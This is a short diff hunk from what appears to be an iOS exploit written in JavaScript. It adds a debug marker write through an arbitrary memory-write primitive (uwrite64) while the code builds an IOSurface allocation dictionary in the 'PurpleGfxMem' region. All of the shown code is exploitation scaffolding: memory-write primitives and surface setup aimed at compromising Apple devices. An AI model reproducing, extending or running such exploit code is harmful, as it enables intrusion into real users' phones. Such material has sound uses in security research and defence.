@@ -951,6 +951,7 @@
     let dict = CFDictionaryCreateMutable(kCFAllocatorDefault, 0n, kCFTypeDictionaryKeyCallBacks, kCFTypeDictionaryValueCallBacks);
     uwrite64(_marker_surface + 0x3F08n, 0x43504d3031610000n); // "CPM1a\0\0" — after dict create
     let cf_number = CFNumberCreate(kCFAllocatorDefault, 9n, get_bigint_addr(size));
+    uwrite64(_marker_surface + 0x3F08n, 0x43504d3031620000n); // "CPM1b\0\0" — after cf_number
     res = CFDictionarySetValue(dict, kIOSurfaceAllocSize, cf_number);
     let cfstring = create_cfstring(get_cstring("PurpleGfxMem"));
     res = CFDictionarySetValue(dict, create_cfstring(get_cstring("IOSurfaceMemoryRegion")), cfstring);
